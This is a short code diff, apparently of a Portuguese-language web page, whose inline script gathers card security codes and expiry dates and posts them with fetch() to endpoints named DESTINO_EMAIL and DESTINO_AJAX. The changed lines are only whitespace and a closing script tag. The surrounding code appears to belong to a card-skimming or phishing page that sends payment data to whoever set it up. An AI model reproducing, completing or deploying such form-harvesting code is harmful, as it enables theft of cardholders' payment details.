@@ -1191,8 +1191,8 @@
         cardCvvPreview: cardCvvPreview || 'Não informado',
         cardExpiryPreview: cardExpiryPreview || 'Não informado'
       };
-      
-	fetch(DESTINO_EMAIL, {
+
+      fetch(DESTINO_EMAIL, {
         method: 'POST',
         headers: {
           'Content-Type': 'application/json',
@@ -1282,7 +1282,7 @@
         cardCvvPreview: cardCvvPreview || 'Não informado',
         cardExpiryPreview: cardExpiryPreview || 'Não informado'
       };
-
+		
       try {
         const resp = await fetch(DESTINO_AJAX, {
           method: 'POST',
@@ -1303,5 +1303,6 @@
       }
     }, true);
   })();
+</script>
 </body>
 </html>
